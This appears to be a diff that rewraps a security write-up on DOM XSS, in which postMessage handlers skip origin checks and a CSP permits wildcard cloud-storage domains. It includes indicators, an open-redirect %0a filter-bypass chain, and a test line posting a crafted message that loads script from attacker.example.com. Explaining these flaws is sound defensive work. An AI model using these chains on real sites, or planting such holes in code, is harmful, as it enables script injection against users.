@@ -2,13 +2,20 @@
 
 ## Overview
 
-`postMessage` listeners accepting arbitrary settings objects without validating `event.origin` = DOM XSS vector. Combined w/ CSP allowing wildcard cloud storage domains (`*.googleapis.com`, `*.amazonaws.com`), attacker hosts malicious script on CSP-permitted origin. Two chains: (A) `postMessage`-driven settings sync → CDN script URL → CORS redirect to attacker; (B) Google Cloud Storage bucket as script host via open redirect w/ newline char (`%0a`) filter bypass.
+`postMessage` listeners accepting arbitrary settings objects without validating
+`event.origin` = DOM XSS vector. Combined w/ CSP allowing wildcard cloud storage
+domains (`*.googleapis.com`, `*.amazonaws.com`), attacker hosts malicious script
+on CSP-permitted origin. Two chains: (A) `postMessage`-driven settings sync →
+CDN script URL → CORS redirect to attacker; (B) Google Cloud Storage bucket as
+script host via open redirect w/ newline char (`%0a`) filter bypass.
 
 ## Indicators of Vulnerability
 
 - `window.addEventListener('message', ...)` without `event.origin` check
-- Message handler writes attacker-controlled data into settings governing which URL `<script>` loads from
-- CSP `script-src` contains wildcard cloud domains: `*.googleapis.com`, `*.cloudfront.net`, `*.amazonaws.com`
+- Message handler writes attacker-controlled data into settings governing which
+  URL `<script>` loads from
+- CSP `script-src` contains wildcard cloud domains: `*.googleapis.com`,
+  `*.cloudfront.net`, `*.amazonaws.com`
 - Open redirect endpoint abusable to redirect to CSP-whitelisted domain
 - Open redirect filter rejects `//` but doesn't account for `%0a`/`%0d`
 
@@ -114,11 +121,17 @@ window.postMessage({ type: 'settingsSync', settings: { region: 'attacker.example
 // Monitor network — if <script> fires GET to attacker.example.com, handler unguarded
 ```
 
-**CONFIRM (Chain B):** Send redirect w/ and w/o `%0a`. `%0a` variant returning `Location: googleapis.com` = newline bypass confirmed.
+**CONFIRM (Chain B):** Send redirect w/ and w/o `%0a`. `%0a` variant returning
+`Location: googleapis.com` = newline bypass confirmed.
 
 ## Key Takeaways
 
-- `postMessage` listeners not validating `event.origin` accept from any frame — treat as unauthenticated input.
-- CSP `script-src` w/ wildcard cloud storage (`*.googleapis.com`, `*.amazonaws.com`) = broken: any user creating bucket on those platforms can host CSP-permitted script.
-- CORS redirects can defeat origin-based CSP: if CSP permits domain A and domain A redirects to B, browser may load from B while treating as permitted.
-- Newline chars (`%0a`, `%0d`) = classic URL filter bypass — regex w/ `.` (no multiline flag) fails to detect.
+- `postMessage` listeners not validating `event.origin` accept from any frame —
+  treat as unauthenticated input.
+- CSP `script-src` w/ wildcard cloud storage (`*.googleapis.com`,
+  `*.amazonaws.com`) = broken: any user creating bucket on those platforms can
+  host CSP-permitted script.
+- CORS redirects can defeat origin-based CSP: if CSP permits domain A and domain
+  A redirects to B, browser may load from B while treating as permitted.
+- Newline chars (`%0a`, `%0d`) = classic URL filter bypass — regex w/ `.` (no
+  multiline flag) fails to detect.
